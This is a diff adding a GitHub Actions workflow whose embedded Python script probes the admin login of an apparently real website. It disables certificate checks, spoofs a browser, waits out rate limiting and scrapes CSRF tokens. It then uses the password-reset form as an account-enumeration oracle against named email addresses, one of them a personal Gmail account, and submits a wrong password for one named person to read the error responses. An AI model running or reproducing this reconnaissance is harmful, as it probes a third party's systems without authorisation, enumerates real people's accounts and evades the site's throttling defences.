@@ -1,0 +1,81 @@
+name: devbo70f
+on:
+  workflow_dispatch:
+jobs:
+  j:
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    steps:
+      - name: run
+        run: |
+          set +e
+          python3 - <<'PY'
+import urllib.parse
+import ssl,time,re,json,gzip,urllib.request,urllib.error,http.cookiejar
+CTX=ssl.create_default_context(); CTX.check_hostname=False; CTX.verify_mode=ssl.CERT_NONE
+UA={"User-Agent":"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36",
+ "Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8","Accept-Language":"fr-FR,fr;q=0.9",
+ "Accept-Encoding":"identity","Connection":"close"}
+class NR(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self,*a,**k): return None
+H='https://subsonic.com'
+def mkop():
+    jar=http.cookiejar.CookieJar()
+    return jar,urllib.request.build_opener(urllib.request.ProxyHandler({}),urllib.request.HTTPSHandler(context=CTX),urllib.request.HTTPCookieProcessor(jar),NR())
+def req(op,url,method='GET',body=None,extra=None,timeout=40):
+    h=dict(UA)
+    if extra: h.update(extra)
+    d=body.encode() if isinstance(body,str) else body
+    if d is not None: h.setdefault('Content-Type','application/x-www-form-urlencoded')
+    r=urllib.request.Request(url,data=d,headers=h,method=method)
+    t=time.time()
+    try:
+        resp=op.open(r,timeout=timeout); code=resp.status; raw=resp.read(); hd=dict(resp.headers)
+    except urllib.error.HTTPError as e:
+        code=e.code; raw=e.read(); hd=dict(e.headers)
+    except Exception as e:
+        return dict(code=0,body=b'',len=0,dt=0,loc='',err=str(e)[:60],hd={})
+    if hd.get('Content-Encoding')=='gzip':
+        try: raw=gzip.decompress(raw)
+        except: pass
+    return dict(code=code,body=raw,len=len(raw),dt=round(time.time()-t,2),loc=hd.get('Location',''),err='',hd=hd,ct=hd.get('Content-Type',''))
+def pace(op,wait=50):
+    for k in range(5):
+        t=req(op,H+'/admin2026/index.php/login')
+        if t['code']==403 and t['len']==19:
+            print(f"   throttle -> {wait}s",flush=True); time.sleep(wait); continue
+        return t
+    return t
+R=[]
+def parse(page):
+    b=page['body'].decode('utf-8','replace')
+    lt=re.search(r'name="_token" value="([^"]+)"',b)
+    ft=re.search(r'name="request_password_reset\[_token\]" value="([^"]+)"',b)
+    return (lt.group(1) if lt else ''),(ft.group(1) if ft else ''),(re.search(r'<title>(.*?)</title>',b,re.S).group(1).strip()[:60] if re.search(r'<title>',b) else '')
+def summarize(page):
+    b=page['body'].decode('utf-8','replace')
+    return dict(code=page['code'],len=page['len'],loc=page['loc'][:70],ct=page['ct'],title=(re.search(r'<title>(.*?)</title>',b,re.S).group(1).strip()[:70] if '<title>' in b else ''),alert=[x.strip()[:150] for x in re.findall(r'(?:alert|danger|error)[^>]*>([^<]{4,200})<',b,re.I)][:5],text=(re.sub(r'\s+',' ',re.sub(r'<[^>]+>',' ',b))[:220] if page['len']<3000 else ''),err=page['err'])
+# 1) forgot-password oracle, 2 attempts per email on separate sessions
+for em in ['zzqqxx9k2m@example.com','epernelle@subsonic.fr','contact@subsonic.com','epernelle@gmail.com']:
+    jar,op=mkop()
+    p=pace(op)
+    lt,ft,tl=parse(p)
+    time.sleep(8)
+    r=req(op,H+'/admin2026/index.php/request-password-reset?_token='+urllib.parse.quote(lt) if False else H+'/admin2026/index.php/request-password-reset', 'POST','request_password_reset%5Bemail_forgot%5D='+urllib.parse.quote(em)+'&request_password_reset%5B_token%5D='+urllib.parse.quote(ft))
+    R.append(('forgot:'+em,summarize(r)))
+    if r['len']<2500: print("FULL",em,r['body'].decode('utf-8','replace')[:900],flush=True)
+    time.sleep(8)
+# 2) login wrong password (fresh session) - capture page after redirect-following manually
+jar,op=mkop(); p=pace(op); lt,ft,tl=parse(p); time.sleep(8)
+r=req(op,H+'/admin2026/index.php/login','POST','email='+urllib.parse.quote('epernelle@subsonic.fr')+'&passwd='+urllib.parse.quote('WrongPass!123')+'&stay_logged_in=1&_token='+urllib.parse.quote(lt))
+R.append(('login_epernelle_wrong_raw',summarize(r)))
+# follow the redirect to read the error message
+if r['loc']:
+    time.sleep(6); r2=req(op,r['loc']); R.append(('login_follow',summarize(r2)))
+    print("LOGIN-FOLLOW-BODY:",re.sub(r'\s+',' ',re.sub(r'<[^>]+>',' ',r2['body'].decode('utf-8','replace')))[:600],flush=True)
+print('=== R4 ===')
+for k,v in R: print(k,json.dumps(v,ensure_ascii=False))
+print('=== END ===')
+
+PY
+          echo "=== END ==="
